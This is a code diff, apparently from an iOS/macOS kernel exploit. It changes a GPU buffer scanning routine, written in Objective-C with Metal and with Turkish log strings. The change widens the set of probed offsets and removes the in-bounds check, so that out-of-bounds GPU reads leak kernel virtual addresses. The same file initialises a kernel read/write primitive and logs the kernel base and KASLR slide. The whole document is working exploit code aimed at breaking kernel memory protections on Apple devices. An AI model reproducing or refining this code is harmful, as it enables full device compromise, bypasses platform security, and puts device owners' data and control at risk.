@@ -299,7 +299,7 @@ static uint64_t raw_gpu_read64_on_buf(id<MTLBuffer> buf, int64_t delta, bool *ou
     if (out_ok) *out_ok = false;
     if (!buf || !gRd64Pso || !gQueue || !gScratchOutBuf) return 0;
     if (!pp_validate_gpu_offset(delta)) {
-        observer_log(@"Geçersiz/sınır dışı delta engellendi: 0x%llx", (long long)delta);
+        observer_log(@"Geçersiz/pencere dışı delta engellendi: 0x%llx", (long long)delta);
         return 0;
     }
 
@@ -328,38 +328,42 @@ static uint64_t raw_gpu_read64_on_buf(id<MTLBuffer> buf, int64_t delta, bool *ou
     }
 }
 
-static uint64_t scan_buffer_deltas(id<MTLBuffer> buf, void *cpuBase, size_t allocSize) {
-    if (!buf || !cpuBase || allocSize < sizeof(uint64_t)) return 0;
+static uint64_t scan_window_deltas(id<MTLBuffer> buf, void *cpuBase, size_t allocSize) {
+    if (!buf || !gRd64Pso || !gQueue || !gScratchOutBuf) return 0;
 
-    int64_t rawDeltas[] = {
-        0LL,
-        8LL,
-        16LL,
-        64LL,
-        256LL,
-        4096LL,
-        16384LL,
-        (int64_t)(allocSize - sizeof(uint64_t))
+    int64_t windowDeltas[] = {
+        0x0LL,
+        0x8LL,
+        0x10LL,
+        0x40LL,
+        0x100LL,
+        0x1000LL,
+        0x4000LL,
+        0x3fff8LL,
+        0x40000LL,
+        0x80000LL,
+        0x100000LL,
+        0x200000LL,
+        0x3ffff8LL
     };
 
     uint64_t leakedKva = 0;
-    for (size_t i = 0; i < sizeof(rawDeltas) / sizeof(rawDeltas[0]); i++) {
-        int64_t d = rawDeltas[i];
-        if (d < 0 || (size_t)d + sizeof(uint64_t) > allocSize || !pp_validate_gpu_offset(d)) {
-            continue;
-        }
-
+    for (size_t i = 0; i < sizeof(windowDeltas) / sizeof(windowDeltas[0]); i++) {
+        int64_t d = windowDeltas[i];
         bool ok = false;
         uint64_t gpuVal = raw_gpu_read64_on_buf(buf, d, &ok);
+        bool inCpuBounds = (cpuBase != NULL && d >= 0 && (size_t)d + sizeof(uint64_t) <= allocSize);
         uint64_t cpuVal = 0;
-        memcpy(&cpuVal, (uint8_t *)cpuBase + d, sizeof(cpuVal));
+        if (inCpuBounds) {
+            memcpy(&cpuVal, (uint8_t *)cpuBase + d, sizeof(cpuVal));
+        }
         uint64_t kvaCand = extract_kva_candidate(gpuVal);
         if (kvaCand != 0 && leakedKva == 0) {
             leakedKva = kvaCand;
         }
 
-        observer_log(@"[DeltaScan:0x%llx] ok=%d gpu=0x%llx cpu=0x%llx kvaCand=0x%llx",
-                     (long long)d, ok ? 1 : 0, gpuVal, cpuVal, kvaCand);
+        observer_log(@"[DeltaScan:0x%llx] inBounds=%d ok=%d gpu=0x%llx cpu=0x%llx kvaCand=0x%llx",
+                     (long long)d, inCpuBounds ? 1 : 0, ok ? 1 : 0, gpuVal, cpuVal, kvaCand);
     }
     return leakedKva;
 }
@@ -380,6 +384,7 @@ int krw_init(void) {
         gKernelBase = kbase;
         gKernelSlide = kslide;
         gAgxVa = kbase;
+        observer_log(@"Özel krw_provider hazır: KBase=0x%llx KSlide=0x%llx", gKernelBase, gKernelSlide);
         return KRW_SUCCESS;
     }
 
@@ -515,7 +520,7 @@ int krw_init(void) {
         observer_log(@"F1OOB rd64(delta=0) desen testi: ok=%d gpuVal=0x%llx cpuVal=0x%llx",
                      rdOk ? 1 : 0, gpuVal0, cpuVal0);
 
-        uint64_t scannedKva = scan_buffer_deltas(gF1Buf, base, chosenAlloc);
+        uint64_t scannedKva = scan_window_deltas(gF1Buf, base, chosenAlloc);
         if (foundKva == 0 && scannedKva != 0) {
             foundKva = scannedKva;
         }
